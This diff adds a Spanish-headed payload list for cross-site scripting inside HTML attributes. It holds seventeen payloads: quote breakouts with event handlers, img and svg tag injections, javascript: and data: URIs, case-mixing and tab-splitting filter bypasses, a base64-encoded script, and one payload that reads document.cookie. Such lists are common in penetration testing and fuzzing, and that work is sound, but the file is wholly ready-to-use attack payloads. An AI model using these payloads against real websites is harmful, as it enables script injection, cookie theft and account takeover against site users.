@@ -1,0 +1,17 @@
+# XSS - Inyeccion dentro de atributos HTML
+" onmouseover="alert(1)
+" onfocus="alert(1)" autofocus="
+" onclick="alert(1)
+' onmouseover='alert(1)
+' autofocus onfocus='alert(1)
+"><img src=x onerror=alert(1)>
+"><svg onload=alert(1)>
+" style="xss:expression(alert(1))
+javascript:alert(1)
+javascript:alert(document.cookie)
+jaVasCript:alert(1)
+java\tscript:alert(1)
+data:text/html,<script>alert(1)</script>
+data:text/html;base64,PHNjcmlwdD5hbGVydCgxKTwvc2NyaXB0Pg==
+" href="javascript:alert(1)
+" src="javascript:alert(1)
